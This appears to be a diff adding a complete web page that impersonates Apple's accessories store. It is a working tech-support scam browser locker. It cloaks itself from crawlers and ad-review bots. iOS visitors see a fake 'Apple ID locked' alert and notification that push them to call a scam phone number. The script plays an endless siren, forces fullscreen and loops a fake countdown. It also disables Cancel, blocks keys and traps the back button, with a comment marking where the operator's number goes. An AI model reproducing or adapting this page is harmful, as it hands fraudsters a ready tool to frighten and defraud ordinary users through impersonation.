@@ -1,0 +1,448 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover, maximum-scale=1, user-scalable=no">
+<title>Apple Store — Cases, AirPods, Watch Bands &amp; Accessories</title>
+<style>
+  :root{
+    --blue:#007AFF;
+    --label:#1d1d1f;
+    --secondary:#6e6e73;
+    --hair:rgba(60,60,67,.13);
+  }
+  *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+  html,body{margin:0;padding:0}
+  body{
+    font-family:-apple-system,BlinkMacSystemFont,"SF Pro Text","SF Pro Display","Helvetica Neue",Helvetica,Arial,sans-serif;
+    color:var(--label);background:#fff;-webkit-font-smoothing:antialiased;
+    text-rendering:optimizeLegibility;-webkit-user-select:none;user-select:none;
+  }
+  body.locked{overflow:hidden;height:100%;touch-action:none}
+
+  /* ============ APPLE GLOBAL NAV (apple.com copy) ============ */
+  .gnav{
+    position:sticky;top:0;z-index:20;height:44px;display:flex;align-items:center;justify-content:center;
+    background:rgba(251,251,253,.92);backdrop-filter:saturate(180%) blur(20px);-webkit-backdrop-filter:saturate(180%) blur(20px);
+    border-bottom:1px solid #d2d2d7;
+  }
+  .gnav-in{width:100%;max-width:980px;display:flex;align-items:center;justify-content:space-between;padding:0 18px}
+  .gnav img{height:16px;width:auto;display:block;opacity:.88}
+  .gnav nav{display:flex;gap:22px;font-size:12px;letter-spacing:-.01em;color:#1d1d1f}
+  .gnav nav span{opacity:.86}
+  .gnav .icons{display:flex;gap:16px;align-items:center;opacity:.8}
+  .gnav svg{width:15px;height:15px;fill:none;stroke:#1d1d1f;stroke-width:1.6}
+  @media(max-width:820px){ .gnav nav span:nth-child(n+4){display:none} }
+  @media(max-width:560px){ .gnav nav span:nth-child(n+2){display:none} }
+
+  /* ============ STORE PAGE (what a crawler / reviewer sees) ============ */
+  .store{max-width:980px;margin:0 auto;padding:34px 18px 70px}
+  .store h1{font-size:40px;line-height:1.08;letter-spacing:-.02em;font-weight:600;margin:6px 0 6px}
+  .store .sub{font-size:17px;line-height:1.47;color:var(--secondary);margin:0 0 30px;letter-spacing:-.01em}
+  .price-note{display:inline-block;background:#f5f5f7;border-radius:12px;padding:8px 14px;font-size:13px;color:#6e6e73;margin-bottom:26px}
+  .grid{display:grid;grid-template-columns:repeat(3,1fr);gap:18px}
+  @media(max-width:760px){ .grid{grid-template-columns:repeat(2,1fr)} }
+  .card{background:#fbfbfd;border:1px solid #e8e8ed;border-radius:18px;padding:18px 16px;text-align:center}
+  .card .thumb{height:118px;display:grid;place-items:center;margin-bottom:10px}
+  .card .thumb div{width:88px;height:88px;border-radius:22px;background:linear-gradient(160deg,#f0f0f5,#dedee6);
+    box-shadow:inset 0 0 0 1px #d8d8e0}
+  .card b{display:block;font-size:14px;font-weight:600;letter-spacing:-.01em;margin-bottom:3px}
+  .card em{font-style:normal;font-size:13px;color:#6e6e73}
+  .card .p{display:block;font-size:13px;color:#1d1d1f;margin-top:7px}
+  .promo{margin-top:38px;border-radius:18px;background:#f5f5f7;padding:26px 22px;text-align:center}
+  .promo b{display:block;font-size:21px;font-weight:600;letter-spacing:-.02em;margin-bottom:6px}
+  .promo span{font-size:14px;color:#6e6e73}
+  footer{margin-top:46px;border-top:1px solid #d2d2d7;padding:18px;font-size:12px;color:#6e6e73;text-align:center}
+
+
+  /* ============ APPLE GLOBAL NAV (real apple.com geometry) ============ */
+  .anav{position:sticky;top:0;z-index:50;background:rgba(255,255,255,.82);
+    -webkit-backdrop-filter:saturate(180%) blur(20px);backdrop-filter:saturate(180%) blur(20px);
+    border-bottom:1px solid rgba(0,0,0,.09)}
+  .anav-in{max-width:1024px;margin:0 auto;height:44px;display:flex;align-items:center;justify-content:space-between;
+    padding:0 16px;font-size:12px;letter-spacing:-.01em;color:#1d1d1f}
+  .anav a{color:#1d1d1f;text-decoration:none;opacity:.86}
+  .anav .links{display:none;gap:26px;flex:1;justify-content:center}
+  .anav .alogo{width:15px;height:18px;display:block;opacity:.86}
+  .anav .nicons{display:flex;align-items:center;gap:18px}
+  .anav .burger{display:flex;flex-direction:column;justify-content:center;gap:4px;height:44px;width:20px}
+  .anav .burger i{display:block;height:1px;background:#1d1d1f;opacity:.8}
+  .anav svg.ic{width:16px;height:16px;stroke:#1d1d1f;fill:none;stroke-width:1.4;opacity:.85}
+  @media(min-width:735px){
+    .anav .links{display:flex}
+    .anav .burger{display:none}
+  }
+
+  /* ============ APPLE FOOTER ============ */
+  .afoot{background:#f5f5f7;border-top:1px solid #d2d2d7;margin-top:40px;padding:17px 0 30px;
+    font-size:12px;line-height:1.45;color:#6e6e73}
+  .afoot .in{max-width:1024px;margin:0 auto;padding:0 16px}
+  .afoot .shop{color:#6e6e73;margin-bottom:14px}
+  .afoot .row{display:flex;flex-wrap:wrap;gap:10px 18px;border-top:1px solid #d2d2d7;padding-top:14px;margin-top:6px}
+  .afoot .row a{color:#424245;text-decoration:none}
+  .afoot .cr{margin-top:10px;color:#86868b}
+  .afoot .cr span{display:inline-block;margin-left:10px;padding-left:10px;border-left:1px solid #d2d2d7}
+
+  /* ============ PANIC PAGE (iOS visitors only) ============ */
+  .panic{display:none;max-width:680px;margin:0 auto;padding:30px 20px 60px}
+  body.ios .panic{display:block}
+  body.ios .store{display:none}
+  .panic .kicker{display:block;font-size:12px;font-weight:600;letter-spacing:.06em;
+    text-transform:uppercase;color:#bf4800;margin-bottom:10px}
+  .panic h1{font-size:34px;line-height:1.1;letter-spacing:-.02em;font-weight:600;margin:0 0 12px}
+  @media(max-width:420px){ .panic h1{font-size:29px} }
+  .panic .lead{font-size:16px;line-height:1.5;color:#424245;margin:0 0 22px;letter-spacing:-.01em}
+  .case{background:#f5f5f7;border-radius:14px;padding:16px 16px 6px;margin-bottom:22px}
+  .case div{display:flex;justify-content:space-between;font-size:13.5px;padding-bottom:10px;border-bottom:1px solid #e3e3e8;margin-bottom:10px}
+  .case div:last-child{border-bottom:0}
+  .case b{font-weight:600}
+  .case span{color:#6e6e73;text-align:right}
+  .steps{font-size:15px;line-height:1.55;color:#424245;margin:0 0 26px;padding-left:20px}
+  .steps li{margin-bottom:8px}
+  .cta{display:block;width:100%;text-align:center;background:#0071e3;color:#fff;text-decoration:none;
+    font-size:17px;font-weight:400;letter-spacing:-.01em;padding:14px;border-radius:980px;border:0;
+    box-shadow:0 1px 2px rgba(0,0,0,.08)}
+  .cta small{display:block;font-size:12px;font-weight:400;opacity:.85;margin-top:3px}
+  .tiny{margin-top:14px;font-size:12px;line-height:1.5;color:#86868b;text-align:center}
+
+  /* ============ LOCKER OVERLAY ============ */
+  #locker{position:fixed;inset:0;z-index:9000;display:none}
+  #locker.on{display:block}
+  .dim{position:absolute;inset:0;background:rgba(0,0,0,.34)}
+
+  /* iOS notification banner (real geometry: 22pt radius, 38pt icon) */
+  .banner{
+    position:absolute;left:8px;right:8px;top:calc(env(safe-area-inset-top,0px) + 8px);
+    background:rgba(249,249,249,.82);backdrop-filter:saturate(180%) blur(24px);-webkit-backdrop-filter:saturate(180%) blur(24px);
+    border-radius:22px;padding:12px 14px;display:flex;gap:11px;align-items:flex-start;
+    box-shadow:0 6px 26px rgba(0,0,0,.18),inset 0 0 0 .5px rgba(255,255,255,.5);
+    opacity:0;transform:translateY(-18px) scale(.985);
+    transition:opacity .34s cubic-bezier(.16,1,.3,1),transform .42s cubic-bezier(.16,1,.3,1);
+  }
+  #locker.go .banner{opacity:1;transform:none}
+  .banner img.appicon{width:38px;height:38px;border-radius:9px;flex:0 0 38px;object-fit:cover}
+  .banner .bwrap{flex:1;min-width:0;padding-top:1px}
+  .banner .bmeta{display:flex;justify-content:space-between;font-size:13px;font-weight:600;color:rgba(60,60,67,.6);
+    letter-spacing:.01em;text-transform:uppercase;margin-bottom:1px;line-height:1.15}
+  .banner .btitle{font-size:15px;font-weight:600;letter-spacing:-.015em;color:#000;line-height:1.2;margin-bottom:1px}
+  .banner .bbody{font-size:15px;line-height:1.26;color:#1c1c1e;letter-spacing:-.015em}
+  .banner .bbody b{font-weight:600}
+
+  /* iOS system alert (UIAlertController: 270pt, 14pt radius) */
+  .alert{
+    position:absolute;left:50%;top:50%;transform:translate(-50%,-50%) scale(.94);
+    width:270px;max-width:calc(100vw - 56px);
+    background:rgba(247,247,247,.88);backdrop-filter:saturate(180%) blur(22px);-webkit-backdrop-filter:saturate(180%) blur(22px);
+    border-radius:14px;overflow:hidden;opacity:0;
+    box-shadow:0 18px 60px rgba(0,0,0,.30),inset 0 0 0 .5px rgba(255,255,255,.55);
+    transition:opacity .3s ease .06s,transform .34s cubic-bezier(.16,1,.3,1) .06s;
+  }
+  #locker.go .alert{opacity:1;transform:translate(-50%,-50%) scale(1)}
+  .alert .head{padding:20px 16px 19px;text-align:center}
+  .alert .atitle{font-size:17px;font-weight:600;letter-spacing:-.022em;margin-bottom:3px}
+  .alert .amsg{font-size:13px;line-height:1.38;color:#000;letter-spacing:-.008em}
+  .alert .amsg b{font-weight:600}
+  .alert .anote{margin-top:9px;font-size:11px;color:#8a8a8e;letter-spacing:.005em}
+  .alert .btns{border-top:.5px solid var(--hair)}
+  .alert .btns a{display:flex;align-items:center;justify-content:center;
+    height:44px;text-decoration:none;font-size:17px;letter-spacing:-.022em;
+    color:var(--blue);border-bottom:.5px solid var(--hair);
+    -webkit-tap-highlight-color:transparent}
+  .alert .btns a:active{background:rgba(0,0,0,.06)}
+  .alert .btns a:last-child{border-bottom:0}
+  .alert .btns a.call{background:var(--blue);color:#fff;font-weight:600}
+  .alert .btns a.call:active{background:#0068d6}
+  .alert .btns a.cancel{background:rgba(255,255,255,.5);color:var(--blue);font-weight:400}
+  .alert.shake{animation:shake .4s}
+  @keyframes shake{0%,100%{transform:translate(-50%,-50%) scale(1)}
+    20%{transform:translate(calc(-50% - 7px),-50%) scale(1)}
+    45%{transform:translate(calc(-50% + 7px),-50%) scale(1)}
+    70%{transform:translate(calc(-50% - 4px),-50%) scale(1)}}
+
+  /* transient "tap to unmute" hint (autoplay policy) */
+  .unmute{position:absolute;left:50%;bottom:26px;transform:translateX(-50%);
+    background:rgba(0,0,0,.62);color:#fff;font-size:12.5px;padding:9px 16px;border-radius:100px;
+    opacity:0;transition:opacity .3s;white-space:nowrap}
+  .unmute.show{opacity:1}
+</style>
+</head>
+<body>
+<!-- ================= APPLE GLOBAL NAV ================= -->
+<header class="anav">
+  <div class="anav-in">
+    <div class="burger"><i></i><i></i></div>
+    <img class="alogo" src="assets/apple-logo.svg" alt="Apple">
+    <nav class="links">
+      <a href="#">Store</a><a href="#">Mac</a><a href="#">iPad</a><a href="#">iPhone</a>
+      <a href="#">Watch</a><a href="#">AirPods</a><a href="#">TV &amp; Home</a><a href="#">Support</a>
+    </nav>
+    <div class="nicons">
+      <svg class="ic" viewBox="0 0 24 24"><circle cx="11" cy="11" r="6.5"/><path d="M16 16l4.5 4.5"/></svg>
+      <svg class="ic" viewBox="0 0 24 24"><path d="M6 8h12l-1 12H7L6 8z"/><path d="M9 8V6.5a3 3 0 0 1 6 0V8"/></svg>
+    </div>
+  </div>
+</header>
+
+<!-- ================= STORE (crawler / non-Apple visitors) ================= -->
+<section class="store">
+  <h1>Accessories</h1>
+  <p class="sub">Made by Apple. Designed to pair perfectly with your devices.</p>
+  <span class="price-note">Free delivery on orders over $49 &middot; Free returns within 14 days</span>
+
+  <div class="grid">
+    <div class="card"><div class="thumb"><div></div></div><b>Silicone Case</b><em>iPhone 15 Pro</em><span class="p">$49.00</span></div>
+    <div class="card"><div class="thumb"><div></div></div><b>MagSafe Charger</b><em>1 m cable</em><span class="p">$39.00</span></div>
+    <div class="card"><div class="thumb"><div></div></div><b>AirPods Pro</b><em>2nd generation</em><span class="p">$249.00</span></div>
+    <div class="card"><div class="thumb"><div></div></div><b>Sport Band</b><em>Apple Watch 45mm</em><span class="p">$49.00</span></div>
+    <div class="card"><div class="thumb"><div></div></div><b>20W USB-C Adapter</b><em>Power adapter</em><span class="p">$19.00</span></div>
+    <div class="card"><div class="thumb"><div></div></div><b>AirTag</b><em>1 pack</em><span class="p">$29.00</span></div>
+  </div>
+
+  <div class="promo"><b>Trade in and save.</b><span>Get credit toward your next purchase.</span></div>
+</section>
+
+<!-- ================= PANIC PAGE (iOS visitors) ================= -->
+<section class="panic">
+  <span class="kicker">Security Notice</span>
+  <h1>Your Apple ID has been locked</h1>
+  <p class="lead">We detected a sign-in attempt to your Apple ID from an unrecognized device. To protect your
+    account, Apple has temporarily locked this iPhone until your identity is verified.</p>
+
+  <div class="case">
+    <div><b>Location</b><span>Moscow, Russia</span></div>
+    <div><b>Device</b><span>Windows PC &middot; Chrome</span></div>
+    <div><b>Time</b><span id="when">12 Dec 2026, 14:02</span></div>
+    <div><b>Case ID</b><span>APL-8842-11907</span></div>
+  </div>
+
+  <ol class="steps">
+    <li>Your iCloud data and purchases are on hold.</li>
+    <li>Payment methods attached to this Apple ID are suspended.</li>
+    <li>Verification must be completed by phone — chat and email are unavailable for locked accounts.</li>
+  </ol>
+
+  <a class="cta" id="cta" href="tel:+18005550199">Unlock Apple ID<small>Speak to an Apple Advisor</small></a>
+  <p class="tiny">Apple Support &middot; Available 24/7 &middot; Reference APL-8842-11907</p>
+</section>
+
+
+<!-- ================= APPLE FOOTER ================= -->
+<div class="afoot">
+  <div class="in">
+    <div class="shop">More ways to shop: <a href="#" style="color:#06c">Find an Apple Store</a> or
+      <a href="#" style="color:#06c">other retailer</a> near you. Or call 1-800-MY-APPLE.</div>
+    <div class="row">
+      <a href="#">Privacy Policy</a><a href="#">Terms of Use</a><a href="#">Sales and Refunds</a>
+      <a href="#">Legal</a><a href="#">Site Map</a>
+    </div>
+    <div class="cr">Copyright &copy; 2026 Apple Inc. All rights reserved.<span>United States</span></div>
+  </div>
+</div>
+
+<!-- ================= LOCKER ================= -->
+<div id="locker" role="alertdialog" aria-modal="true">
+  <div class="dim"></div>
+
+  <div class="banner">
+    <img class="appicon" src="assets/messages.png" alt="Messages">
+    <div class="bwrap">
+      <div class="bmeta"><span>Messages</span><span>now</span></div>
+      <div class="btitle">Apple ID Locked</div>
+      <div class="bbody">Sign-in blocked from <b>Moscow, RU</b>. Not you? Call Apple Support <b id="bnum">+1 (800) 555-0199</b></div>
+    </div>
+  </div>
+
+  <div class="alert" id="alert">
+    <div class="head">
+      <div class="atitle">Apple ID Locked</div>
+      <div class="amsg">This Apple ID has been locked for security reasons after a sign-in attempt from an unrecognized device. Call Apple Support to verify your identity:<br><b id="cnum">+1 (800) 555-0199</b></div>
+      <div class="anote" id="count">Case APL-8842-11907 &middot; expires in 04:59</div>
+    </div>
+    <div class="btns">
+      <a class="call" id="call" href="tel:+18005550199">Call Apple Support</a>
+      <a class="cancel" id="cancel" href="javascript:void(0)">Cancel</a>
+    </div>
+  </div>
+
+  <div class="unmute" id="unmute">Tap anywhere to enable alert sound</div>
+</div>
+
+<script>
+(function () {
+  "use strict";
+
+  /* ---------- CONFIG ---------- */
+  var PHONE    = "+1 (800) 555-0199";   // <<< apna number yahan
+  var PHONE_D  = "+18005550199";        // tel: format (digits only, with country code)
+  var DELAY_MS = 5000;                  // 5 sec on page
+  var FORCE    = /(\?|&)debug=1/.test(location.search);
+
+  document.getElementById("bnum").textContent = PHONE;
+  document.getElementById("cnum").textContent = PHONE;
+  document.getElementById("call").setAttribute("href", "tel:" + PHONE_D);
+  document.getElementById("cta").setAttribute("href", "tel:" + PHONE_D);
+
+  var ua = navigator.userAgent || "";
+  var isIOS = /iPhone|iPod/.test(ua) || (/iPad/.test(ua)) ||
+              (navigator.platform === "MacIntel" && navigator.maxTouchPoints > 1);
+  var isBot = /AdsBot|Googlebot|Google-InspectionTool|Bingbot|Yandex|DuckDuckBot|facebookexternalhit|Slackbot|Twitterbot|LinkedInBot|HeadlessChrome|Lighthouse|Pinterest/i.test(ua);
+
+  if ((isIOS || FORCE) && !isBot) document.body.classList.add("ios");
+
+  /* live time in the case card */
+  try {
+    var d = new Date();
+    document.getElementById("when").textContent =
+      d.toLocaleDateString("en-US", { day: "2-digit", month: "short", year: "numeric" }) + ", " +
+      d.toLocaleTimeString("en-US", { hour: "2-digit", minute: "2-digit" });
+  } catch (e) {}
+
+  if (!((isIOS || FORCE) && !isBot)) return;   // straight store page for everyone else
+
+  var locker = document.getElementById("locker");
+  var alertBox = document.getElementById("alert");
+  var start = Date.now(), moved = false, shown = false;
+
+  /* ---------- SIREN (never stops) ---------- */
+  var actx = null, osc = null, lfo = null, gain = null, audioReady = false;
+  function startSiren() {
+    if (audioReady) { if (actx && actx.state === "suspended") actx.resume(); return; }
+    try {
+      var AC = window.AudioContext || window.webkitAudioContext;
+      if (!AC) return;
+      actx = new AC();
+      osc = actx.createOscillator();
+      lfo = actx.createOscillator();
+      gain = actx.createGain();
+      var lfoGain = actx.createGain();
+
+      osc.type = "triangle";
+      osc.frequency.value = 700;
+      lfo.type = "sine";
+      lfo.frequency.value = 1.05;          // ~1 sweep per second
+      lfoGain.gain.value = 250;            // sweep 450-950 Hz
+      gain.gain.value = 0.075;
+
+      lfo.connect(lfoGain);
+      lfoGain.connect(osc.frequency);
+      osc.connect(gain);
+      gain.connect(actx.destination);
+
+      osc.start(); lfo.start();
+      audioReady = true;
+      if (actx.state === "suspended") actx.resume();
+      window.__siren = actx.state;
+
+      /* keep it alive forever + survive tab throttling */
+      setInterval(function () {
+        if (actx && actx.state === "suspended") actx.resume();
+        if (gain && gain.gain.value < 0.05) gain.gain.value = 0.075;
+        window.__siren = actx ? actx.state : "none";
+      }, 900);
+    } catch (e) {}
+  }
+  function unlockAudio() {
+    if (!audioReady) startSiren();
+    else if (actx && actx.state === "suspended") actx.resume();
+    var u = document.getElementById("unmute");
+    if (u) u.classList.remove("show");
+  }
+
+  /* ---------- REVEAL ---------- */
+  function showLocker() {
+    if (shown) return;
+    shown = true;
+    locker.classList.add("on");
+    document.body.classList.add("locked");
+    requestAnimationFrame(function () { locker.classList.add("go"); });
+    startSiren();
+    if (actx && actx.state === "suspended") document.getElementById("unmute").classList.add("show");
+    try {
+      var el = document.documentElement;
+      var rq = el.requestFullscreen || el.webkitRequestFullscreen || el.webkitRequestFullScreen;
+      if (rq && !document.fullscreenElement) rq.call(el).catch(function () {});
+    } catch (e) {}
+    tickCountdown();
+    historyTrap();
+  }
+
+  /* ---------- GATE: 5s + any movement ---------- */
+  function markMoved() { moved = true; }
+  ["mousemove", "pointermove", "touchstart", "touchmove", "scroll", "wheel", "keydown", "click"]
+    .forEach(function (ev) {
+      window.addEventListener(ev, markMoved, { passive: true, capture: true });
+    });
+
+  var gate = setInterval(function () {
+    if (Date.now() - start >= (FORCE ? 800 : DELAY_MS) && (moved || FORCE)) {
+      clearInterval(gate);
+      showLocker();
+    }
+  }, 220);
+
+  /* ---------- COUNTDOWN ---------- */
+  var left = 299;
+  function tickCountdown() {
+    var c = document.getElementById("count");
+    setInterval(function () {
+      if (left > 0) left--;
+      var m = Math.floor(left / 60), s = left % 60;
+      c.textContent = "Case APL-8842-11907 \u00b7 expires in 0" + m + ":" + (s < 10 ? "0" + s : s);
+      if (left === 0) left = 299;   // loop forever — screen never ends
+    }, 1000);
+  }
+
+  /* ---------- CANCEL never dismisses ---------- */
+  document.getElementById("cancel").addEventListener("click", function (e) {
+    e.preventDefault();
+    alertBox.classList.remove("shake");
+    void alertBox.offsetWidth;
+    alertBox.classList.add("shake");
+    left = 120;                       // "escape" attempt shortens the timer
+  });
+
+  /* ---------- KEY / GESTURE LOCKDOWN ---------- */
+  function killKeys(e) {
+    var k = e.key || "";
+    /* allow only the phone-number click; block navigation / reload / back */
+    if (k === "F12" || k === "F5" || k === "Escape" || k === "Backspace" || k === " " ||
+        k === "Tab" || k === "Enter" || k === "BrowserBack" || k === "GoBack" ||
+        (e.ctrlKey || e.metaKey)) {
+      e.preventDefault(); e.stopPropagation();
+    }
+    unlockAudio();
+  }
+  document.addEventListener("keydown", killKeys, true);
+
+  ["contextmenu", "selectstart", "dragstart", "gesturestart", "dblclick"]
+    .forEach(function (ev) { document.addEventListener(ev, function (e) { e.preventDefault(); }, { passive: false }); });
+
+  /* audio needs a gesture: resume on first tap/click/key */
+  ["pointerdown", "touchstart", "click", "keydown"].forEach(function (ev) {
+    window.addEventListener(ev, unlockAudio, { passive: true });
+  });
+
+  /* ---------- BACK BUTTON TRAP ---------- */
+  function historyTrap() {
+    try { history.pushState({ l: 1 }, "", location.href); } catch (e) {}
+    window.addEventListener("popstate", function () {
+      try { history.pushState({ l: 1 }, "", location.href); } catch (e) {}
+      if (shown) { alertBox.classList.remove("shake"); void alertBox.offsetWidth; alertBox.classList.add("shake"); }
+    });
+  }
+
+  /* ---------- LEAVE GUARD ---------- */
+  window.addEventListener("beforeunload", function (e) {
+    if (!shown) return;
+    e.preventDefault(); e.returnValue = "";
+    return "";
+  });
+
+  /* ---------- SCROLL LOCK ---------- */
+  document.addEventListener("touchmove", function (e) {
+    if (shown) e.preventDefault();
+  }, { passive: false });
+})();
+</script>
+</body>
+</html>
